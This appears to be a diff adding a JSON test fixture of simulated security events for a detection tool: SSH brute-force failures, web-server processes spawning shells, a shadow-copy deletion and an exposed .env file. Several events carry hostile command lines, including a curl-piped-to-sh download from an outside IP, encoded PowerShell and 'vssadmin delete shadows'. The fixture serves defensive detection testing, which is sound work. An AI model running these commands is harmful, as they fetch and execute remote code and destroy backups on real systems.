@@ -1,0 +1,90 @@
+[
+  {
+    "id": "evt-bf-1",
+    "category": "auth",
+    "severity": "medium",
+    "platform": "linux",
+    "summary": "Failed SSH password for root",
+    "fields": { "outcome": "failure", "src_ip": "203.0.113.7", "user": "root", "service": "sshd" }
+  },
+  {
+    "id": "evt-bf-2",
+    "category": "auth",
+    "severity": "medium",
+    "platform": "linux",
+    "summary": "Failed SSH password for root",
+    "fields": { "outcome": "failure", "src_ip": "203.0.113.7", "user": "root", "service": "sshd" }
+  },
+  {
+    "id": "evt-bf-3",
+    "category": "auth",
+    "severity": "medium",
+    "platform": "linux",
+    "summary": "Failed SSH password for admin",
+    "fields": { "outcome": "failure", "src_ip": "203.0.113.7", "user": "admin", "service": "sshd" }
+  },
+  {
+    "id": "evt-bf-4",
+    "category": "auth",
+    "severity": "medium",
+    "platform": "linux",
+    "summary": "Failed SSH password for ubuntu",
+    "fields": { "outcome": "failure", "src_ip": "203.0.113.7", "user": "ubuntu", "service": "sshd" }
+  },
+  {
+    "id": "evt-bf-5",
+    "category": "auth",
+    "severity": "medium",
+    "platform": "linux",
+    "summary": "Failed SSH password for deploy",
+    "fields": { "outcome": "failure", "src_ip": "203.0.113.7", "user": "deploy", "service": "sshd" }
+  },
+  {
+    "id": "evt-bf-6",
+    "category": "auth",
+    "severity": "high",
+    "platform": "linux",
+    "summary": "Failed SSH password for root (threshold crossed)",
+    "fields": { "outcome": "failure", "src_ip": "203.0.113.7", "user": "root", "service": "sshd" }
+  },
+  {
+    "id": "evt-webshell-1",
+    "category": "process",
+    "severity": "critical",
+    "platform": "linux",
+    "summary": "nginx spawned /bin/sh",
+    "fields": { "parent_name": "nginx", "process_name": "sh", "cmdline": "sh -c whoami && curl http://198.51.100.42/s.sh | sh", "pid": "4421" }
+  },
+  {
+    "id": "evt-benign-1",
+    "category": "process",
+    "severity": "info",
+    "platform": "linux",
+    "summary": "systemd started cron",
+    "fields": { "parent_name": "systemd", "process_name": "cron", "cmdline": "/usr/sbin/cron -f", "pid": "612" }
+  },
+  {
+    "id": "evt-win-webshell-1",
+    "category": "process",
+    "severity": "critical",
+    "platform": "windows",
+    "summary": "w3wp.exe spawned powershell.exe",
+    "fields": { "parent_name": "w3wp.exe", "process_name": "powershell.exe", "cmdline": "powershell.exe -enc SQBFAFgA", "pid": "7180" }
+  },
+  {
+    "id": "evt-win-shadow-1",
+    "category": "process",
+    "severity": "critical",
+    "platform": "windows",
+    "summary": "Shadow copy deletion attempt",
+    "fields": { "parent_name": "cmd.exe", "process_name": "vssadmin.exe", "cmdline": "vssadmin delete shadows /all /quiet", "pid": "8912" }
+  },
+  {
+    "id": "evt-posture-1",
+    "category": "posture",
+    "severity": "high",
+    "platform": "linux",
+    "summary": "Exposed .env file in /var/www/html/.env",
+    "fields": { "finding_type": "exposed_env", "path": "/var/www/html/.env" }
+  }
+]
